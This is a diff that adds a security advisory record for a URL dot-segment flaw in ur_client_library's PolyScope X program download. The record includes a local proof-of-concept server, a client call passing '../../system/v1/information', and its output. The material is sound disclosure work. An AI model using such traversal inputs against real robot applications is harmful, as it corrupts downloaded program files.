@@ -1,0 +1,35 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-vq5c-9vcq-h9rw",
+  "modified": "2026-12-18T12:16:51Z",
+  "published": "2026-12-18T12:16:51Z",
+  "summary": "Program name is not encoded in the PolyScope X program download URL (request-target manipulation)",
+  "details": "### Summary\r\n\r\nIn ur_client_library versions 2.7.0 to 2.17.x, `DashboardClient::commandDownloadProgram()`\r\nfor PolyScope X added the program name to the request URL without encoding or checks.\r\nA program name with path separators or dot-segments (for example\r\n`../../system/v1/information`) makes the client request a different Robot API route.\r\nThe client then saves the body of that response to the destination file as a\r\ndownloaded program and reports success. Version 2.18.0 fixes this.\r\n\r\n### Credits\r\nReported by Aditya Gupta  (Attify)\r\n\r\n### Details\r\n\r\n`DashboardClientImplX::commandDownloadProgram()` (`src/ur/dashboard_client_implementation_x.cpp`)\r\ncreated the URL with string concatenation:\r\n\r\n    auto response = get(\"/programs/v1/\" + program_name, false);\r\n    if (response.ok)\r\n    {\r\n      std::ofstream save_file(save_path, std::ios_base::out);\r\n      ...\r\n      save_file << response.message;\r\n      response.message = \"Downloaded program to \" + save_path;\r\n    }\r\n\r\nThe function had these problems:\r\n\r\n1. It did not percent-encode the program name. It did not reject `/`, `\\`, `.`/`..`\r\n   segments, percent-encoded forms of these characters, or control characters.\r\n2. It saved any 2xx response body. It did not check that the body is a program\r\n   export for the requested program.\r\n3. It wrote directly into the destination file.\r\n\r\nVersion 2.18.0 (#622) changes the function:\r\n\r\n- It decodes the program name completely, and accepts it only if it is one path\r\n  segment without separators, dot-segments, or control characters. Then it encodes\r\n  the name with `httplib::encode_path_component()`.\r\n- It checks that the response is a program export, and that its\r\n  `program.programInformation.name` is the requested name.\r\n- It writes the file to a temporary file first, and moves it to the destination\r\n  only after all checks pass.\r\n\r\nNo other Robot API route in the client builds its URL from caller input.\r\n\r\n### Proof of concept\r\n\r\nYou do not need a robot. This fake Robot API server records the request target and\r\nreturns 200 with a JSON body for every route:\r\n\r\n    # server.py\r\n    import json\r\n    from http.server import BaseHTTPRequestHandler, HTTPServer\r\n    class H(BaseHTTPRequestHandler):\r\n        def do_GET(self):\r\n            print(\"request target:\", self.path, flush=True)\r\n            if self.path.endswith(\"/openapi.json\"):\r\n                body = {\"info\": {\"version\": \"3.1.4\"}}\r\n            else:  # stands in for any non-program Robot API route\r\n                body = {\"serialNumber\": \"20265000001\", \"robotType\": \"UR5e\"}\r\n            data = json.dumps(body).encode()\r\n            self.send_response(200); self.send_header(\"Content-Type\", \"application/json\")\r\n            self.send_header(\"Content-Length\", str(len(data))); self.end_headers(); self.wfile.write(data)\r\n    HTTPServer((\"127.0.0.1\", 18082), H).serve_forever()\r\n\r\nClient program:\r\n\r\n    #include <ur_client_library/ur/dashboard_client.h>\r\n    #include <iostream>\r\n\r\n    int main()\r\n    {\r\n      urcl::DashboardClient client(\"127.0.0.1:18082\",\r\n                                   urcl::DashboardClient::ClientPolicy::POLYSCOPE_X);\r\n      client.connect();\r\n      auto r = client.commandDownloadProgramWithResponse(\"../../system/v1/information\",\r\n                                                         \"/tmp/out.urpx\");\r\n      std::cout << \"ok: \" << r.ok << \" message: \" << r.message << std::endl;\r\n    }\r\n\r\nWith version 2.17.0:\r\n\r\n    request target: /universal-robots/robot-api/programs/v1/../../system/v1/information\r\n    ok: 1 message: Downloaded program to /tmp/out.urpx\r\n    $ cat /tmp/out.urpx\r\n    {\"serialNumber\": \"20265000001\", \"robotType\": \"UR5e\"}\r\n\r\nThe client sends the dot-segments without changes. A server that normalizes the\r\npath (RFC 3986) serves `/universal-robots/robot-api/system/v1/information`.\r\n\r\nWith version 2.18.0, the client sends no request and saves no file:\r\n\r\n    ok: 0 message: Program name must be a single path segment without separators, dot-segments, or control characters: '../../system/v1/information'\r\n\r\n### Impact\r\n\r\nThis is a request-target manipulation (CWE-23, CWE-116) with an effect on the\r\nintegrity of the downloaded file. An attacker who can give a program name to an\r\napplication that calls `commandDownloadProgram()` with the PolyScope X client policy\r\ncan make the application store the response of a different Robot API GET route as a\r\nprogram file. The application reports a successful download. Tools that later read or\r\nupload this file then work with data that is not a program.\r\n\r\nThe attacker cannot read data that the application could not already read through the\r\nRobot API. The issue does not give access to files on the controller and it does not\r\nsend commands to the robot. Applications that use only fixed program names are not\r\naffected.\r\n\r\nWorkaround: update to 2.18.0 or later. If you cannot update, accept only known program\r\nnames (an allowlist), or reject names that contain `/`, `\\`, `%`, `..`, or control\r\ncharacters. Before you use a downloaded file, check that it is a program export.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "ur_client_library"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.7.0"
+            },
+            {
+              "fixed": "2.18.0"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/UniversalRobots/Universal_Robots_Client_Library/security/advisories/GHSA-vq5c-9vcq-h9rw"
+    }
+  ]
+}
